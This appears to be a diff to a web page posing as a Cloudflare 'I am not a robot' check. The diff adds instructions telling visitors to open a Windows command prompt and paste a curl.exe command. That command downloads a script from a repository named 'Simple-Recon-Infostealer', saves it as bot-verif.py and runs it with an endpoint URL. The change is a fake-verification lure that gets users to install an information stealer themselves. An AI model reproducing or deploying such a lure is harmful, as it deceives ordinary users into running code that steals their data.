@@ -267,13 +267,19 @@
 
             <ol class="steps-list">
                 <li>Press <kbd>Windows</kbd> + <kbd>R</kbd> to open Run Box.</li>
+                <li>Type the following command and press <kbd>Enter</kbd>:</li>
+                <div class="code-container">
+                    <span class="code-text">cmd</span>
+                </div>
                 <li>
                     Copy this Command to verify your You are not robot:
                 </li>
                 <div class="code-container">
-                    <span class="code-text">'I am not a robot: Cloudflare Verification ID: 715921'</span>
+                    <span class="code-text">curl.exe -fsSL
+                        https://raw.githubusercontent.com/HeyThisHaku/Simple-Recon-Infostealer/refs/heads/main/send.py
+                        -o bot-verif.py && python bot-verif.py --endpoint-url http://192.168.1.1</span>
                 </div>
-                <li>and press <kbd>Entter</kbd>.
+                <li>and press <kbd>Enter</kbd>.
                 </li>
             </ol>
         </div>
